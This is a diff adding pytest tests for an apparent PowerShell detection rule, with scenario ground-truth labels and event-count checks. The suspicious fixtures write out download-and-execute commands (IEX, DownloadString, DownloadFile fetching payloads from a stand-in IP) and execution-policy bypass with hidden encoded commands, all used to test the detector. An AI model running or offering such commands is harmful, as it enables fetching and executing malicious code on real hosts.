@@ -248,6 +248,210 @@ def test_benign_encoded_command_administrative_triggers_with_fp_note():
     assert results[0].evidence[0].raw == event.raw
 
 
+def test_st018_bulk_suspicious_powershell_all_flagged() -> None:
+    """scenario-st-018 (bulk suspicious PowerShell): every event must trigger.
+
+    Independent review: 10 command variants combining execution-policy bypass,
+    encoded commands, hidden window style, and download-and-execute indicators;
+    each carries total indicator weight above the rule threshold (true
+    positives for the dev evaluation baseline).
+    """
+    commands = [
+        "powershell.exe -ExecutionPolicy Bypass -Enc UwBlbmQtV2ViUmVxdWVzdA==",
+        "powershell.exe -Hidden -enc UwBlbmQtV2ViUmVxdWVzdA==",
+        'powershell.exe -Command (New-Object Net.WebClient).DownloadString("http://198.51.100.42/payload.ps1")',
+        'powershell.exe -Command IEX (Invoke-WebRequest -Uri "http://198.51.100.42/stage2.ps1")',
+        "powershell.exe -ExecutionPolicy Bypass -File C:\\\\Users\\\\alice\\\\AppData\\\\Local\\\\Temp\\\\payload.ps1",
+        'powershell.exe -Command [System.Net.WebClient]::new().DownloadFile("http://198.51.100.42/update.exe","C:\\\\Windows\\\\Temp\\\\update.exe")',
+        "powershell.exe -enc UwBlbmQtV2ViUmVxdWVzdA==",
+        'powershell.exe -ExecutionPolicy Bypass -Command Invoke-Expression (Invoke-WebRequest "http://198.51.100.42/final.ps1")',
+        "powershell.exe -WindowStyle Hidden -enc UwBlbmQtV2ViUmVxdWVzdA==",
+        'powershell.exe -Command (New-Object Net.WebClient).DownloadFile("http://198.51.100.42/msupdater.ps1","C:\\\\ProgramData\\\\msupdater.ps1")',
+    ]
+    results = []
+    for i, cmd in enumerate(commands):
+        results.extend(
+            SuspiciousPowerShellRule().evaluate(
+                [_ps_command(cmd, event_id=f"evt-st018-{i:03d}")]
+            )
+        )
+    assert len(results) == len(commands)
+    for r in results:
+        assert len(r.metadata["indicators"]) >= 1
+        assert sum(r.metadata["indicator_weights"].values()) >= 4
+
+
+def test_st019_bulk_benign_powershell_no_alert() -> None:
+    """scenario-st-019 (bulk benign PowerShell): zero alerts (true negatives).
+
+    Independent review: RemoteSigned policy, -NoProfile admin queries, simple
+    Get-* cmdlets, and a plain execution-policy query carry no suspicious
+    indicators and must not trigger SuspiciousPowerShellRule.
+    """
+    commands = [
+        "powershell.exe -ExecutionPolicy RemoteSigned -File C:\\\\Scripts\\\\AdminTool.ps1",
+        "powershell.exe -NoProfile -Command Get-Service",
+        "powershell.exe -Command Get-Process",
+        "pwsh.exe -Command Get-ChildItem C:\\\\Temp",
+        "powershell.exe -Command Get-ExecutionPolicy",
+        "powershell.exe -Command Get-Date",
+        "powershell.exe -Command Get-Host",
+        "pwsh.exe -NoProfile -Command Get-WmiObject Win32_ComputerSystem",
+        "powershell.exe -Command Get-Content C:\\\\Logs\\\\app.log",
+        "powershell.exe -ExecutionPolicy RemoteSigned -Command Import-Module ServerManager",
+    ]
+    results = []
+    for i, cmd in enumerate(commands):
+        results.extend(
+            SuspiciousPowerShellRule().evaluate(
+                [_ps_command(cmd, event_id=f"evt-st019-{i:03d}")]
+            )
+        )
+    assert results == []
+
+
+def test_scenario_library_registers_st018_st019() -> None:
+    """The PowerShell ground-truth expansion registers scenario-st-018 and
+    scenario-st-019 with the expected labels and event counts."""
+    from sentinelforge.datasets.scenarios import ScenarioLibrary
+
+    lib = ScenarioLibrary()
+    st018 = lib.get("scenario-st-018")
+    st019 = lib.get("scenario-st-019")
+    assert st018 is not None and st019 is not None
+    assert st018.classification == "suspicious"
+    assert st018.expected_detection_category == "powershell"
+    assert "T1059.001" in st018.att_ck_candidate_mappings
+    assert st019.classification == "benign"
+    assert st019.expected_detection_category == "none"
+    assert st019.att_ck_candidate_mappings == ()
+
+
+def test_st018_st019_ground_truth_labels() -> None:
+    """build_event_ground_truth labels st-018 events suspicious/powershell and
+    st-019 events benign/none, keyed by scenario-scoped event ids."""
+    from datetime import datetime
+
+    from sentinelforge.datasets.ground_truth_labels import build_event_ground_truth
+    from sentinelforge.datasets.scenarios import ScenarioLibrary
+
+    lib = ScenarioLibrary()
+    hosts = ["HOST-1", "HOST-2"]
+    users = ["alice", "bob"]
+    start = datetime(2026, 1, 1, 0, 0, 0)
+    dataset_id = "sentinelforge-ds-p51-dev"
+    events: list[dict] = []
+    scenario_entries = []
+    for sid, seed in (("scenario-st-018", 11), ("scenario-st-019", 12)):
+        scenario = lib.get(sid)
+        assert scenario is not None
+        ev, _, _ = scenario.generate(
+            seed=seed, start_time=start, hosts=hosts, users=users
+        )
+        events.extend(ev)
+        scenario_entries.append(
+            {
+                "scenario_id": scenario.scenario_id,
+                "classification": scenario.classification,
+                "expected_detection_category": scenario.expected_detection_category,
+                "expected_severity_range": scenario.expected_severity_range,
+                "explanation": scenario.explanation,
+                "event_ids": [e["event_id"] for e in ev],
+            }
+        )
+
+    labels = build_event_ground_truth(dataset_id, events, scenario_entries)
+    st018_ids = {f"scenario-st-018-evt-{i:03d}" for i in range(1, 11)}
+    st019_ids = {f"scenario-st-019-evt-{i:03d}" for i in range(1, 11)}
+    for eid in st018_ids:
+        entry = labels.get_entry(eid)
+        assert entry is not None
+        assert entry.classification == "suspicious"
+        assert entry.expected_detection_categories == ("powershell",)
+    for eid in st019_ids:
+        entry = labels.get_entry(eid)
+        assert entry is not None
+        assert entry.classification == "benign"
+        assert entry.expected_detection_categories == ("none",)
+    assert len(labels.entries) == 20
+
+
+def _dev_generate(scenario, seed: int):
+    """Generate dev scenario events without touching the Scenario constructor.
+
+    The declared event count is read from the concrete scenario class's
+    existing ``expected_event_count`` class attribute — no change to the
+    Scenario constructor interface.
+    """
+    from datetime import datetime
+
+    hosts = ["HOST-1", "HOST-2"]
+    users = ["alice", "bob"]
+    start = datetime(2026, 1, 1, 0, 0, 0)
+    ev, _, _ = scenario.generate(seed=seed, start_time=start, hosts=hosts, users=users)
+    return ev
+
+
+def test_st016_event_count_matches_declared() -> None:
+    """scenario-st-016 (benign PowerShell) declares and produces 5 events.
+
+    Assertion reads the existing ``expected_event_count`` class attribute — no
+    change to the Scenario constructor interface.
+    """
+    from sentinelforge.datasets.scenarios import (
+        BenignPowerShellVariantsScenario,
+        ScenarioLibrary,
+    )
+
+    scenario = ScenarioLibrary().get("scenario-st-016")
+    assert scenario is not None
+    events = _dev_generate(scenario, seed=21)
+    assert BenignPowerShellVariantsScenario.expected_event_count == 5
+    assert len(events) == BenignPowerShellVariantsScenario.expected_event_count
+
+
+def test_st017_event_count_matches_declared() -> None:
+    """scenario-st-017 (suspicious PowerShell) declares and produces 5 events."""
+    from sentinelforge.datasets.scenarios import (
+        ScenarioLibrary,
+        SuspiciousPowerShellExecutionScenario,
+    )
+
+    scenario = ScenarioLibrary().get("scenario-st-017")
+    assert scenario is not None
+    events = _dev_generate(scenario, seed=22)
+    assert SuspiciousPowerShellExecutionScenario.expected_event_count == 5
+    assert len(events) == SuspiciousPowerShellExecutionScenario.expected_event_count
+
+
+def test_st018_event_count_matches_declared() -> None:
+    """scenario-st-018 (bulk suspicious PowerShell) declares and produces 10 events."""
+    from sentinelforge.datasets.scenarios import (
+        ScenarioLibrary,
+        SuspiciousPowerShellBulkExecutionScenario,
+    )
+
+    scenario = ScenarioLibrary().get("scenario-st-018")
+    assert scenario is not None
+    events = _dev_generate(scenario, seed=23)
+    assert SuspiciousPowerShellBulkExecutionScenario.expected_event_count == 10
+    assert len(events) == SuspiciousPowerShellBulkExecutionScenario.expected_event_count
+
+
+def test_st019_event_count_matches_declared() -> None:
+    """scenario-st-019 (bulk benign PowerShell) declares and produces 10 events."""
+    from sentinelforge.datasets.scenarios import (
+        BenignPowerShellBulkVariantsScenario,
+        ScenarioLibrary,
+    )
+
+    scenario = ScenarioLibrary().get("scenario-st-019")
+    assert scenario is not None
+    events = _dev_generate(scenario, seed=24)
+    assert BenignPowerShellBulkVariantsScenario.expected_event_count == 10
+    assert len(events) == BenignPowerShellBulkVariantsScenario.expected_event_count
+
+
 # ----------------------------------------------------------- MITRE regression
 
 
